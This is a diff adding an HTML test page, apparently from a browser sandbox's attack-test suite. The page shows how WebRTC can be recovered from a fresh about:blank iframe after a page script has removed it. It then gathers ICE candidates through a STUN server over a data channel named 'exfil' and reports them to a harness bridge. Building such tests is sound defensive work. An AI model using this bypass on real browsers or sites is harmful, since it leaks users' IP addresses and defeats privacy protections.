@@ -1,0 +1,26 @@
+<!doctype html>
+<meta charset="utf-8" />
+<title>attack: WebRTC taken from an about:blank frame</title>
+<!-- ATTACK: where RTCPeerConnection is removed from the page by a script that
+     runs first, a new about:blank frame has a fresh set of globals. Reading it
+     synchronously, before that script can reach the new frame, gets it back.
+     frame-src does not apply to about:blank. -->
+<script>
+  const canary = ((window.bridge.getArgs() || {}).args || {}).canary || {};
+  const r = { attack: 'webrtc-blank-frame', candidates: [] };
+  let sent = false;
+  const finish = () => { if (!sent) { sent = true; window.bridge.emit('done', r); } };
+  try {
+    const f = document.createElement('iframe');
+    document.documentElement.appendChild(f);
+    const RTC = f.contentWindow.RTCPeerConnection;
+    r.gotConstructor = typeof RTC;
+    const pc = new RTC({ iceServers: [{ urls: canary.stun }] });
+    pc.onicecandidate = (e) => { if (e.candidate) r.candidates.push(e.candidate.candidate); };
+    pc.createDataChannel('exfil');
+    pc.createOffer().then((o) => pc.setLocalDescription(o)).catch((e) => { r.offerError = String(e); });
+  } catch (e) {
+    r.threw = String(e);
+  }
+  setTimeout(finish, 2500);
+</script>
